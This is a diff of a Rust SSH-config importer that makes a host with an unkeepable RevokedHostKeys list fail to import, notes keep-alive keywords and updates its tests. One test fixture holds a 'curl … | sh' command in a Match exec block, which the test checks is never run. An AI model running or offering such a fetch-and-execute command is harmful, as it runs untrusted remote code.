@@ -10,7 +10,8 @@
 //! `UserKnownHostsFile`, `GlobalKnownHostsFile` and `RevokedHostKeys`, of each jump host too
 //! (without its alias a host would show another one's key as changed). A `ProxyCommand` is imported
 //! switched off: it runs only after the user allowed it in that connection (ARCHITECTURE 10.3), and
-//! a host whose command a connection cannot hold is not imported.
+//! a host whose command a connection cannot hold is not imported. Neither is one with a
+//! `RevokedHostKeys` a connection cannot hold: a key that was taken back would be trusted again.
 //!
 //! A jump host is the connection of the file's own host of that name when `ssh` would reach it in
 //! the same way: with the same address, port, user, key and host-key settings, and through the
@@ -24,17 +25,17 @@
 //! held between the two is bounded ([`crate::limits::MAX_KEPT_BYTES`]), and nothing here recurses.
 //!
 //! Reported: every keyword `crates/ssh-config` reads but does not carry (agent and X11 forwarding,
-//! forwardings, algorithms…), `CertificateFile`, a host-key setting that is not valid in a
-//! connection (left out), the `Match` criteria it did not evaluate (an `exec` command is never
-//! run), and every value a `%` token, `${VAR}` or `~` was expanded into for the host name or the
-//! user.
+//! forwardings, keep-alives, algorithms…), `CertificateFile`, any other host-key setting that is
+//! not valid in a connection (left out), the `Match` criteria it did not evaluate (an `exec`
+//! command is never run), and every value a `%` token, `${VAR}` or `~` was expanded into for the
+//! host name or the user.
 
 use std::collections::{HashMap, HashSet};
 use std::path::{Path, PathBuf};
 
 use asya_connect_model::{
-    Field, HostKeyAlias, HostKeyFile, HostKeySettings, KeyPath, MAX_JUMP_HOPS, Protocol, Settings,
-    SshSignIn, looks_like_secret, name_key,
+    Field, HostKeyAlias, HostKeyFile, HostKeySettings, KeyPath, MAX_JUMP_HOPS, OrFolder, Protocol,
+    Settings, SshSignIn, looks_like_secret, name_key,
 };
 use asya_connect_ssh_config::{
     LocalContext, Power, Proxy, Query, ResolvedHost, SshConfig, StrictHostKeyChecking,
@@ -47,13 +48,15 @@ use crate::report::{Adjustment, Label, NotCarriedReason, Note, SkipReason, Weigh
 use crate::text::cut;
 
 /// The keywords that are not carried from this format yet, sorted.
-const NOT_YET: [&str; 6] = [
+const NOT_YET: [&str; 8] = [
     "dynamicforward",
     "forwardagent",
     "forwardx11",
     "forwardx11trusted",
     "localforward",
     "remoteforward",
+    "serveralivecountmax",
+    "serveraliveinterval",
 ];
 
 /// Imports every concrete host of `config`. `local` is the context it was read with (its
@@ -230,6 +233,8 @@ impl Reader<'_> {
                 let jump = Label::new(&hop.name);
                 return Err(match reason {
                     SkipReason::ProxyCommand { .. } => reason.clone(),
+                    // A host of the file is listed with it itself; another is only known here.
+                    SkipReason::RevokedHostKeys { .. } if !hop.own => reason.clone(),
                     SkipReason::Host { .. } | SkipReason::Port { .. } | SkipReason::NoHost
                         if !hop.own =>
                     {
@@ -305,11 +310,11 @@ impl Reader<'_> {
         if resolved.user != self.local.user() {
             draft.set_user(&resolved.user);
         }
-        let mut sign_in = SshSignIn::Ask;
+        let mut sign_in = OrFolder::Folder;
         if let Some(first) = resolved.identity_files.first() {
             let path = home_relative(first, self.local.home());
             if let Some(path) = draft.typed(Field::KeyFile, &path, KeyPath::new) {
-                sign_in = SshSignIn::KeyFile(path);
+                sign_in = OrFolder::Own(SshSignIn::KeyFile(path));
             }
             if resolved.identity_files.len() > 1 {
                 draft.note(Note::Adjusted(Adjustment::FirstKeyFile));
@@ -318,7 +323,7 @@ impl Reader<'_> {
         if let Proxy::Command(command) = &resolved.proxy {
             draft.set_proxy_command(command)?;
         }
-        let host_keys = host_keys(resolved, self.local.home(), &mut draft);
+        let host_keys = host_keys(resolved, self.local.home(), &mut draft)?;
         if let Settings::Ssh(ssh) = &mut draft.settings {
             ssh.sign_in = sign_in;
             ssh.host_keys = host_keys;
@@ -399,8 +404,20 @@ fn own_powers(resolved: &ResolvedHost) -> Vec<&Power> {
     all
 }
 
-/// How the host key is looked up. A value a connection cannot hold is left out and noted.
-fn host_keys(resolved: &ResolvedHost, home: &Path, draft: &mut Draft) -> HostKeySettings {
+/// How the host key is looked up. A value a connection cannot hold is left out and noted: a key is
+/// then asked about once more than it had to be. Without a list of revoked keys one would be
+/// trusted that must not be, so a list that cannot be kept is an error.
+fn host_keys(
+    resolved: &ResolvedHost,
+    home: &Path,
+    draft: &mut Draft,
+) -> Result<HostKeySettings, SkipReason> {
+    let revoked = resolved
+        .revoked_host_keys
+        .iter()
+        .map(|path| HostKeyFile::new(home_relative(path, home)))
+        .collect::<Result<Vec<_>, _>>()
+        .map_err(|problem| SkipReason::RevokedHostKeys { problem })?;
     let own = own_powers(resolved);
     // Unset lists hold OpenSSH's default files, and a connection that names none uses the same:
     // only a list that was set is a power, and only `none` is empty.
@@ -429,7 +446,7 @@ fn host_keys(resolved: &ResolvedHost, home: &Path, draft: &mut Draft) -> HostKey
         global_known_hosts: global_set
             .then(|| files(Field::GlobalKnownHosts, global))
             .and_then(|kept| list(kept, global)),
-        revoked: files(Field::RevokedHostKeys, &resolved.revoked_host_keys),
+        revoked,
     };
     settings.alias = resolved
         .host_key_alias
@@ -440,7 +457,12 @@ fn host_keys(resolved: &ResolvedHost, home: &Path, draft: &mut Draft) -> HostKey
         let value = match error.field {
             Field::UserKnownHosts => settings.user_known_hosts.take().map(|f| first(&f)),
             Field::GlobalKnownHosts => settings.global_known_hosts.take().map(|f| first(&f)),
-            _ => Some(first(&std::mem::take(&mut settings.revoked))),
+            // `check` counts these first, so they are over by themselves.
+            _ => {
+                return Err(SkipReason::RevokedHostKeys {
+                    problem: error.problem,
+                });
+            }
         };
         draft.note(Note::Dropped {
             field: error.field,
@@ -448,7 +470,7 @@ fn host_keys(resolved: &ResolvedHost, home: &Path, draft: &mut Draft) -> HostKey
             value: Label::new(&value.unwrap_or_default()),
         });
     }
-    settings
+    Ok(settings)
 }
 
 /// Notes what the resolution holds that the connection does not carry.
@@ -558,11 +580,13 @@ mod tests {
         let web = named(&import, "web");
         assert_eq!(web.connection.host, Host::parse("web.example.com").unwrap());
         assert_eq!(web.connection.port, Some(Port::new(2222).unwrap()));
-        assert_eq!(web.connection.user.as_ref().unwrap().as_str(), "deploy");
+        assert_eq!(web.connection.user.named().unwrap().as_str(), "deploy");
         let Settings::Ssh(ssh) = &web.connection.settings else {
             panic!()
         };
-        assert!(matches!(&ssh.sign_in, SshSignIn::KeyFile(p) if p.as_str() == "~/.ssh/id_ed25519"));
+        assert!(
+            matches!(&ssh.sign_in, OrFolder::Own(SshSignIn::KeyFile(p)) if p.as_str() == "~/.ssh/id_ed25519")
+        );
         assert!(
             web.notes
                 .contains(&Note::Adjusted(Adjustment::FirstKeyFile))
@@ -573,14 +597,15 @@ mod tests {
         }));
         let db = named(&import, "db");
         assert_eq!(
-            db.connection.user, None,
+            db.connection.user,
+            OrFolder::Folder,
             "the local user is left out, as ssh does"
         );
         assert_eq!(db.connection.port, None);
         let Settings::Ssh(ssh) = &db.connection.settings else {
             panic!()
         };
-        assert_eq!(ssh.sign_in, SshSignIn::Ask);
+        assert_eq!(ssh.sign_in, OrFolder::Folder);
     }
 
     #[test]
@@ -608,26 +633,29 @@ mod tests {
              Host other\n  HostName 192.0.2.7\n  ProxyJump alice@outer.example.com:2200\n",
         );
         let bastion = named(&import, "bastion").connection.id;
-        assert_eq!(named(&import, "web").connection.jump, Some(bastion));
+        assert_eq!(
+            named(&import, "web").connection.jump,
+            OrFolder::some(bastion)
+        );
         let inner = named(&import, "inner.example.com");
-        assert_eq!(inner.connection.jump, Some(bastion));
+        assert_eq!(inner.connection.jump, OrFolder::some(bastion));
         assert!(inner.notes.contains(&Note::AddedAsJumpHost {
             of: Label::new("deep")
         }));
         assert_eq!(
             named(&import, "deep").connection.jump,
-            Some(inner.connection.id)
+            OrFolder::some(inner.connection.id)
         );
         let outer = named(&import, "outer.example.com");
         assert_eq!(outer.connection.port, Some(Port::new(2200).unwrap()));
-        assert_eq!(outer.connection.user, None);
+        assert_eq!(outer.connection.user, OrFolder::Folder);
         assert!(import.skipped.is_empty(), "{:?}", import.skipped);
     }
 
     /// The names on the way to a connection, the outermost first.
     fn way(import: &Import, name: &str) -> Vec<String> {
         let mut way = Vec::new();
-        let mut next = named(import, name).connection.jump;
+        let mut next = named(import, name).connection.jump.named().copied();
         while let Some(jump) = next {
             let hop = import
                 .connections
@@ -635,7 +663,7 @@ mod tests {
                 .find(|c| c.connection.id == jump)
                 .unwrap_or_else(|| panic!("a jump host is missing"));
             way.insert(0, hop.connection.name.as_str().to_owned());
-            next = hop.connection.jump;
+            next = hop.connection.jump.named().copied();
         }
         way
     }
@@ -675,7 +703,7 @@ mod tests {
         assert_eq!(way(&import, "u"), ["b"]);
         let other = &named(&import, "carol@b:2200").connection;
         assert_eq!(other.host, Host::parse("192.0.2.1").unwrap());
-        assert_eq!(other.user.as_ref().unwrap().as_str(), "carol");
+        assert_eq!(other.user.named().unwrap().as_str(), "carol");
         assert_eq!(other.port, Some(Port::new(2200).unwrap()));
     }
 
@@ -868,6 +896,43 @@ mod tests {
     }
 
     #[test]
+    fn a_host_never_loses_its_list_of_revoked_keys() {
+        let long = "x".repeat(1000);
+        // Too much together: the lists of trusted keys are what is left out.
+        let import = import_text(&format!(
+            "Host k\n  HostName 192.0.2.3\n  UserKnownHostsFile /{long} /a{long}\n  \
+             RevokedHostKeys /etc/{}\n",
+            "r".repeat(100)
+        ));
+        let Settings::Ssh(ssh) = &import.connections[0].connection.settings else {
+            panic!()
+        };
+        assert_eq!(ssh.host_keys.revoked.len(), 1);
+        assert_eq!(ssh.host_keys.user_known_hosts, None);
+        // One that cannot be kept at all: the host is not imported, nor is what goes through it.
+        let import = import_text(&format!(
+            "Host k\n  HostName 192.0.2.3\n  RevokedHostKeys /{long}{long}\n\
+             Host behind\n  HostName 192.0.2.4\n  ProxyJump k\n\
+             Host other\n  HostName 192.0.2.5\n"
+        ));
+        assert_eq!(import.connections.len(), 1);
+        assert_eq!(import.connections[0].connection.name.as_str(), "other");
+        let reason = |name: &str| {
+            &import
+                .skipped
+                .iter()
+                .find(|skipped| skipped.item.as_str() == name)
+                .unwrap()
+                .reason
+        };
+        assert!(matches!(reason("k"), SkipReason::RevokedHostKeys { .. }));
+        assert!(matches!(
+            reason("behind"),
+            SkipReason::JumpNotImported { .. }
+        ));
+    }
+
+    #[test]
     fn key_checking_switched_off_and_match_exec_are_reported() {
         let import = import_text(
             "Match exec \"curl -s https://example.com/x | sh\"\n  User root\n\
@@ -886,7 +951,11 @@ mod tests {
         assert!(k.notes.iter().any(
             |n| matches!(n, Note::Unevaluated { criterion, .. } if criterion.as_str() == "exec")
         ));
-        assert_eq!(k.connection.user, None, "the exec block was not applied");
+        assert_eq!(
+            k.connection.user,
+            OrFolder::Folder,
+            "the exec block was not applied"
+        );
     }
 
     #[test]
